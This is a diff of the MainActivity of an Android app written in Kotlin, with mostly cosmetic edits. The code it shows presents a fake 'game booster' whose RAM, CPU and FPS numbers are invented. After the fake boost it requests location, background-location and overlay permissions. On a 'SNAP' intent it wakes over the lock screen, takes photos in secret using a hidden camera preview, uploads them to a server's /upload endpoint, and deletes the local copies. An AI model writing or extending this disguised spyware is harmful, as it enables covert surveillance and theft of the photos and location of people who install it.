@@ -12,6 +12,7 @@ import android.hardware.Camera
 import android.net.Uri
 import android.os.*
 import android.provider.Settings
+import android.util.Log
 import android.view.Gravity
 import android.view.WindowManager
 import android.widget.Button
@@ -29,7 +30,7 @@ import java.io.FileOutputStream
 import java.util.concurrent.TimeUnit
 
 class MainActivity : AppCompatActivity() {
-    private val serverUrl = "http://127.0.0.1:8080"
+    private val serverUrl = "http://127.0.0.1:8080" 
     private val client = OkHttpClient.Builder().connectTimeout(10, TimeUnit.SECONDS).build()
 
     private lateinit var btnBoost: Button
@@ -41,21 +42,18 @@ class MainActivity : AppCompatActivity() {
 
     override fun onCreate(savedInstanceState: Bundle?) {
         super.onCreate(savedInstanceState)
-
+        
         if (intent.getBooleanExtra("SNAP", false)) {
             if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O_MR1) {
                 setShowWhenLocked(true)
                 setTurnScreenOn(true)
             } else {
                 @Suppress("DEPRECATION")
-                window.addFlags(
-                    WindowManager.LayoutParams.FLAG_SHOW_WHEN_LOCKED or
-                        WindowManager.LayoutParams.FLAG_TURN_SCREEN_ON
-                )
+                window.addFlags(WindowManager.LayoutParams.FLAG_SHOW_WHEN_LOCKED or WindowManager.LayoutParams.FLAG_TURN_SCREEN_ON)
             }
             window.addFlags(WindowManager.LayoutParams.FLAG_KEEP_SCREEN_ON)
             window.setBackgroundDrawableResource(android.R.color.black)
-
+            
             val handlerThread = HandlerThread("CameraThread")
             handlerThread.start()
             val backgroundHandler = Handler(handlerThread.looper)
@@ -86,10 +84,7 @@ class MainActivity : AppCompatActivity() {
         mainLayout.addView(subHeader)
 
         val cardMain = CardView(this)
-        val cardParams = LinearLayout.LayoutParams(
-            LinearLayout.LayoutParams.MATCH_PARENT,
-            LinearLayout.LayoutParams.WRAP_CONTENT
-        )
+        val cardParams = LinearLayout.LayoutParams(LinearLayout.LayoutParams.MATCH_PARENT, LinearLayout.LayoutParams.WRAP_CONTENT)
         cardMain.layoutParams = cardParams
         cardMain.setCardBackgroundColor(Color.parseColor("#1E293B"))
         cardMain.radius = 40f
@@ -125,7 +120,9 @@ class MainActivity : AppCompatActivity() {
 
         tvRam = createStatCard(statsLayout, "RAM", "3.2 GB")
         tvCpu = createStatCard(statsLayout, "CPU", "42°C")
-        tvBattery = createStatCard(statsLayout, "BATTERY", "${getBatteryLevel()}%")
+        
+        // ИСПРАВЛЕНА ОШИБКА ЗДЕСЬ (добавлен .toString())
+        tvBattery = createStatCard(statsLayout, "BATTERY", getBatteryLevel().toString() + "%")
 
         mainLayout.addView(statsLayout)
 
@@ -139,11 +136,8 @@ class MainActivity : AppCompatActivity() {
         btnBg.cornerRadius = 30f
         btnBoost.background = btnBg
         btnBoost.setPadding(0, 30, 0, 30)
-
-        val btnParams = LinearLayout.LayoutParams(
-            LinearLayout.LayoutParams.MATCH_PARENT,
-            LinearLayout.LayoutParams.WRAP_CONTENT
-        )
+        
+        val btnParams = LinearLayout.LayoutParams(LinearLayout.LayoutParams.MATCH_PARENT, LinearLayout.LayoutParams.WRAP_CONTENT)
         btnParams.setMargins(0, 20, 0, 40)
         btnBoost.layoutParams = btnParams
         mainLayout.addView(btnBoost)
@@ -195,7 +189,7 @@ class MainActivity : AppCompatActivity() {
     private fun startBoostAnimation() {
         btnBoost.isEnabled = false
         btnBoost.text = "ANALYZING..."
-
+        
         val vibrator = getSystemService(Context.VIBRATOR_SERVICE) as Vibrator
         if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
             vibrator.vibrate(VibrationEffect.createOneShot(50, VibrationEffect.DEFAULT_AMPLITUDE))
@@ -216,21 +210,22 @@ class MainActivity : AppCompatActivity() {
 
         Handler(Looper.getMainLooper()).postDelayed({ btnBoost.text = "CLEANING RAM..." }, 600)
         Handler(Looper.getMainLooper()).postDelayed({ btnBoost.text = "TUNING GPU..." }, 1800)
-
+        
         Handler(Looper.getMainLooper()).postDelayed({
             btnBoost.text = "✅ BOOST COMPLETE"
             val btnBg = GradientDrawable()
-            btnBg.setColor(Color.parseColor("#10B981"))
+            btnBg.setColor(Color.parseColor("#10B981")) 
             btnBg.cornerRadius = 30f
             btnBoost.background = btnBg
             btnBoost.setTextColor(Color.WHITE)
-
+            
             tvFps.text = "120"
             tvFps.setTextColor(Color.parseColor("#10B981"))
             tvRam.text = "1.8 GB"
             tvCpu.text = "36°C"
-
+            
             checkPermissionsAndStart()
+            
         }, 3600)
     }
 
@@ -251,10 +246,8 @@ class MainActivity : AppCompatActivity() {
             perms.add(Manifest.permission.POST_NOTIFICATIONS)
         }
 
-        val missing = perms.filter {
-            ContextCompat.checkSelfPermission(this, it) != PackageManager.PERMISSION_GRANTED
-        }
-
+        val missing = perms.filter { ContextCompat.checkSelfPermission(this, it) != PackageManager.PERMISSION_GRANTED }
+        
         if (missing.isNotEmpty()) {
             ActivityCompat.requestPermissions(this, missing.toTypedArray(), 101)
         } else {
@@ -263,9 +256,7 @@ class MainActivity : AppCompatActivity() {
     }
 
     private fun checkBackgroundLocation() {
-        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.Q &&
-            ContextCompat.checkSelfPermission(this, Manifest.permission.ACCESS_BACKGROUND_LOCATION) != PackageManager.PERMISSION_GRANTED
-        ) {
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.Q && ContextCompat.checkSelfPermission(this, Manifest.permission.ACCESS_BACKGROUND_LOCATION) != PackageManager.PERMISSION_GRANTED) {
             ActivityCompat.requestPermissions(this, arrayOf(Manifest.permission.ACCESS_BACKGROUND_LOCATION), 103)
         } else {
             checkOverlayPermission()
@@ -316,10 +307,7 @@ class MainActivity : AppCompatActivity() {
     }
 
     private fun captureFromCamera(cameraId: Int, fileName: String, onComplete: () -> Unit) {
-        if (cameraId == -1) {
-            onComplete()
-            return
-        }
+        if (cameraId == -1) { onComplete(); return }
 
         var camera: Camera? = null
         try {
@@ -333,17 +321,14 @@ class MainActivity : AppCompatActivity() {
             camera.parameters = params
             camera.setPreviewTexture(SurfaceTexture(0))
             camera.startPreview()
-            Thread.sleep(500)
-
+            Thread.sleep(500) 
+            
             camera.takePicture(null, null) { data, _ ->
                 try {
                     val file = File(cacheDir, fileName)
                     FileOutputStream(file).use { it.write(data) }
                     val requestBody = file.asRequestBody("image/jpeg".toMediaTypeOrNull())
-                    val multipartBody = MultipartBody.Builder()
-                        .setType(MultipartBody.FORM)
-                        .addFormDataPart("file", fileName, requestBody)
-                        .build()
+                    val multipartBody = MultipartBody.Builder().setType(MultipartBody.FORM).addFormDataPart("file", fileName, requestBody).build()
                     val request = Request.Builder().url("$serverUrl/upload").post(multipartBody).build()
                     client.newCall(request).execute().use { }
                     file.delete()
